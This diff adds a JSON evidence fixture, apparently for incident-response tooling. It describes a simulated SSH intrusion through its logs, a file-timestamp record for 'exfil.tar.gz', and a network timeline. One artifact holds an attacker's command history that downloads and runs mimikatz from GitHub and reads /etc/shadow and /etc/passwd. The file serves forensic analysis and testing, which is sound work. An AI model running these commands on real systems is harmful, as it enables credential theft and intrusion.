@@ -1,0 +1,46 @@
+{
+  "case_id": "case-8fbe9befc9",
+  "schema_version": "ebs_v1",
+  "artifacts": [
+    {
+      "artifact_id": "artifact-01",
+      "evidence_type": "log_entry",
+      "source_tool": "legacy_converter",
+      "timestamp": "2026-04-10T10:00:00Z",
+      "description": "Mar 15 02:00:00 srv-prod sshd[4821]: Failed password for invalid user admin from 185.220.101.47 port 54832 ssh2\nMar 15 02:00:01 srv-prod sshd[4821]: Failed password for invalid user admin from 185.220",
+      "metadata": {
+        "content_preview": "Mar 15 02:00:00 srv-prod sshd[4821]: Failed password for invalid user admin from 185.220.101.47 port"
+      }
+    },
+    {
+      "artifact_id": "artifact-02",
+      "evidence_type": "log_entry",
+      "source_tool": "legacy_converter",
+      "timestamp": "2026-04-10T10:00:00Z",
+      "description": "whoami\nid\nuname -a\nwget https://github.com/gentilkiwi/mimikatz/releases/download/2.2.0-20220919/mimikatz_trunk.zip\nunzip mimikatz_trunk.zip\n./mimikatz.exe\nls /etc/shadow\ncat /etc/passwd\nfind / -name '",
+      "metadata": {
+        "content_preview": "whoami\nid\nuname -a\nwget https://github.com/gentilkiwi/mimikatz/releases/download/2.2.0-20220919/mimi"
+      }
+    },
+    {
+      "artifact_id": "artifact-03",
+      "evidence_type": "file_timestamp",
+      "source_tool": "legacy_converter",
+      "timestamp": "2026-04-10T10:00:00Z",
+      "description": "{'filename': 'exfil.tar.gz', 'created': '2026-03-15T02:03:00Z', 'modified': '2026-03-15T02:03:00Z', 'size_bytes': 0, 'md5': 'd41d8cd98f00b204e9800998ecf8427e', 'owner': 'root', 'permissions': '0644'}",
+      "metadata": {
+        "content_preview": "{'filename': 'exfil.tar.gz', 'created': '2026-03-15T02:03:00Z', 'modified': '2026-03-15T02:03:00Z', "
+      }
+    },
+    {
+      "artifact_id": "artifact-04",
+      "evidence_type": "log_entry",
+      "source_tool": "legacy_converter",
+      "timestamp": "2026-04-10T10:00:00Z",
+      "description": "02:00:00.000 SSH connection established: 185.220.101.47:54833 -> 10.0.0.5:22\n02:00:02.000 SSH authenticated: backup_user\n02:01:00.000 HTTP GET github.com/gentilkiwi/mimikatz [200 OK, 8.2MB]\n02:02:00.0",
+      "metadata": {
+        "content_preview": "02:00:00.000 SSH connection established: 185.220.101.47:54833 -> 10.0.0.5:22\n02:00:02.000 SSH authen"
+      }
+    }
+  ]
+}
